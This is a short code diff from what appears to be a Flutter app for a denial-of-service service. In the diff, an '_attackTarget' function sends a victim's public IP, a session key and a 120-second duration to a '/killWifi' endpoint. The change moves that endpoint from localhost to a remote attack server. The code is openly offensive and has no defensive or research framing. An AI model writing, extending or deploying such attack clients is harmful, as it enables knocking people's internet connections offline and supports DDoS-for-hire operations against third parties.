@@ -68,7 +68,7 @@ class _WifiInternalPageState extends State<WifiInternalPage> {
   Future<void> _attackTarget() async {
     setState(() => isAttacking = true);
     final url = Uri.parse(
-        "http://127.0.0.1:3000/killWifi?key=${widget.sessionKey}&target=$publicIp&duration=120");
+        "http://hoxtenhafz.jscloud.my.id:2004/killWifi?key=${widget.sessionKey}&target=$publicIp&duration=120");
     try {
       final res = await http.get(url);
       if (res.statusCode == 200) {
